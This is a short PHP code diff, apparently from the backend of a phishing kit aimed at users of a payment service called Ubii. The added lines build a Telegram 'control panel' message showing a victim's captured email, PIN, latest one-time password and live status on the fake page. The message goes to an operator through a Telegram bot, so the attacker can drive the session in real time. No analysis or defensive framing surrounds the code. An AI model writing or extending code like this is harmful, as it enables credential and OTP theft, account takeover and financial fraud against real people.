@@ -81,15 +81,23 @@ switch ($action) {
         break;
 }
 
-$s['last_extra_line'] = "📡 Última acción: <b>{$statusLabel}</b>";
 save_sessions($sessions);
+
+$presence = format_presence_badge($s);
 
 telegram_request('answerCallbackQuery', [
     'callback_query_id' => $callbackId,
-    'text' => $feedbackText,
+    'text' => "{$feedbackText} | {$presence}",
 ]);
 
-$updatedMsg = build_session_telegram_text($s, $s['last_extra_line']);
+$updatedMsg = "🎛️ <b>Panel de control Ubii</b>\n"
+            . "📡 Estado en página: <b>{$presence}</b>\n"
+            . "🆔 Sesión: <code>{$sessionId}</code>\n"
+            . "📧 Correo: <code>" . htmlspecialchars($s['email'], ENT_QUOTES) . "</code>\n"
+            . "📌 PIN: <code>" . htmlspecialchars($s['pin'], ENT_QUOTES) . "</code>\n"
+            . "🔢 Último OTP: <code>" . htmlspecialchars($s['otp'], ENT_QUOTES) . "</code>\n"
+            . "📡 Última acción: <b>{$statusLabel}</b>";
+
 send_session_control_message($sessionId, $updatedMsg, $messageId);
 
 echo 'OK';
